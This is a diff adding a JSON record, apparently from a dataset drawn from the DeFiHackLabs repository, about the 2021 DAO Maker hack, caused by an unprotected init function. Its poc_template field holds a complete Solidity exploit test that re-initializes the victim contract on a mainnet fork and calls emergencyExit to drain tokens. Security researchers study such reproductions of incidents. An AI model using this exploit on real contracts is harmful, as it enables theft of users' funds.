@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20210903_dao_maker",
+  "slug": "daomaker_badaccesscontro",
+  "vuln_type": "Bad Access Controal",
+  "protocol_name": "DAO Maker",
+  "attack_date": "2021-09-03",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "DAO Maker - Bad Access Controal - Lost: $4 million - Lost: $4 million",
+  "poc_template": "// SPDX-License-Identifier: GPL-3.0\n\npragma solidity ^0.8.13;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n/*\n    Attacker: 0x2708cace7b42302af26f1ab896111d87faeff92f\n    Attack tx: https://etherscan.io/tx/0x96bf6bd14a81cf19939c0b966389daed778c3a9528a6c5dd7a4d980dec966388\n    Affected contracts:\n        0x6e70c88be1d5c2a4c0c8205764d01abe6a3d2e22 - emergencyExit with 13.5M CAPS\n        0xd6c8dd834abeeefa7a663c1265ce840ca457b1ec - emergencyExit with 2.5M CPD, twice\n        0xdd571023d95ff6ce5716bf112ccb752e86212167 - emergencyExit with 1.44M DERC\n        0xa43b89d5e7951d410585360f6808133e8b919289 - emergencyExit with approx 20.6M SHO\n    Root cause: They left the `init` function unprotected. The attacker re-initialized the contract with \n    malicious data and then called `emergencyExit` to get away with the funds.*/\n\ninterface DAOMaker {\n    function init(uint256, uint256[] calldata, uint256[] calldata, address) external;\n    function emergencyExit(\n        address\n    ) external;\n}\n\ncontract ContractTest is Test {\n    DAOMaker daomaker = DAOMaker(0x2FD602Ed1F8cb6DEaBA9BEDd560ffE772eb85940);\n    IERC20 DERC = IERC20(0x9fa69536d1cda4A04cFB50688294de75B505a9aE);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 13_155_320); // fork mainnet block number 13155320\n    }\n\n    function testExploit() public {\n        uint256[] memory releasePeriods = new uint256[](1);\n        releasePeriods[0] = 5_702_400;\n        uint256[] memory releasePercents = new uint256[](1);\n        releasePercents[0] = 10_000;\n\n        emit log_named_decimal_uint(\"Before exploiting, Attacker DERC balance\", DERC.balanceOf(address(this)), 18);\n\n        // initialize to become contract owner\n        daomaker.init(1_640_984_401, releasePeriods, releasePercents, 0x9fa69536d1cda4A04cFB50688294de75B505a9aE);\n\n        // call emergencyExit to drain out the token.\n        daomaker.emergencyExit(address(this));\n\n        emit log_named_decimal_uint(\"After exploiting, Attacker DERC balance\", DERC.balanceOf(address(this)), 18);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2021-09/DaoMaker_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "$4 million"
+  }
+}
